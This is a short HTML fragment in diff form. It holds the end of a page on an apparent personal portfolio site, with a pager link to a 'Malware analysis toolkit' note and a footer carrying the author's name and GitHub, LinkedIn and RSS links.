+<nav class="pager" aria-label="More from this section"><span></span><a href="/portfolio/notes/malware-notes/"><small>Next</small>Malware analysis toolkit</a></nav></article>
+</main>
+<footer><p>Raja Haiqal</p><p><a href="https://github.com/Ha1qal">GitHub</a><a href="https://www.linkedin.com/in/raja-haiqal">LinkedIn</a><a href="/portfolio/feed.xml">RSS</a></p></footer>
+</body>
+</html>
